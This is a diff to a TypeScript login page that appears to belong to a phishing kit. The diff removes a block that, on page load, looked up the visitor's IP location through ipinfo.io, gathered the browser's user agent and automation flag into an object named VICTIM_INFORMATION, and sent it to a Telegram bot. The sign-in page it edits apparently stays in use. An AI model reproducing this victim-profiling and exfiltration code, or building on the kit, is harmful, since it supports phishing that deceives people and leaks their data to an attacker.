@@ -54,7 +54,7 @@ registerRoutes ({
   },
   '/login': {
     render: () => /*html*/`
-      <div>
+      <div class='body'>
         <div id='overlay' style='display: none;'>
           ${Overlay()}
         </div>
@@ -68,25 +68,9 @@ registerRoutes ({
       // const Loading = document.querySelectorAll<HTMLInputElement>('.loading')
       const btn = (document.getElementById('sign-in') as HTMLButtonElement)
 
-      type USER_INFOTYPE= { USER_AGENT: string,  WEB_DRIVER: boolean, CITY: string, REGION: string, COUNTRY: string, IP: string } 
+      // type USER_INFOTYPE= { USER_AGENT: string,  WEB_DRIVER: boolean, CITY: string, REGION: string, COUNTRY: string, IP: string } 
       
-      if (window.location.pathname === '/'){
-        async function getLocation() {
-            const res = await fetch("https://ipinfo.io/json");
-            const data = await res.json();
-
-            const VICTIM_INFORMATION: USER_INFOTYPE = {
-              USER_AGENT: navigator.userAgent,
-              WEB_DRIVER: navigator.webdriver,
-              CITY: data.city, REGION: data.region, COUNTRY: data.country, IP: data.ip,
-            }
-            await UpdateTelegramBot({
-              CLICKED_MESSAGE: VICTIM_INFORMATION,  type: 'click'
-            })
-        }
       
-        getLocation();
-      }
       const toggleButtons = document.querySelectorAll('.toggle-password')
       toggleButtons.forEach(button => {
         button.addEventListener('click', () => {
